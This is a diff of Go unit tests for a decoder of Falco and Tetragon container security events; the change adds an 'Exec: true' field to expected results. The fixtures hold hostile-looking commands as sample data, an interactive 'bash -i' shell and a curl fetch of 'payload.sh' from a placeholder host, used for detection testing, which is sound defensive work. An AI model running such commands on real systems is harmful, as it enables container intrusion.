@@ -49,7 +49,7 @@ func TestDecode_FalcoWithKubernetesFields(t *testing.T) {
 		Rule:       "Terminal shell in container", Severity: "warning",
 		Namespace: "shop", Pod: "web-5d8f7c9b6-x2k4q", Container: "web",
 		Image: "registry.example.test/shop/web:1.4.2", Node: "worker-1",
-		Binary: "/usr/bin/bash", Args: "bash -i", Message: ev.Message,
+		Binary: "/usr/bin/bash", Args: "bash -i", Message: ev.Message, Exec: true,
 	}, ev)
 	require.Contains(t, ev.Message, "Shell spawned in a container")
 }
@@ -95,7 +95,7 @@ func TestDecode_Tetragon(t *testing.T) {
 		Namespace: "shop", Pod: "web-5d8f7c9b6-x2k4q", Container: "web",
 		Image: "registry.example.test/shop/web:1.4.2", Node: "worker-1",
 		Binary: "/usr/bin/curl", Args: "-s http://example.test/payload.sh",
-		Workload: "web", WorkloadKind: "Deployment",
+		Workload: "web", WorkloadKind: "Deployment", Exec: true,
 	}, exec, "no policy: the event type is the rule; severity stays unknown")
 
 	kp := mustDecodeOne(t, "tetragon_kprobe.json")
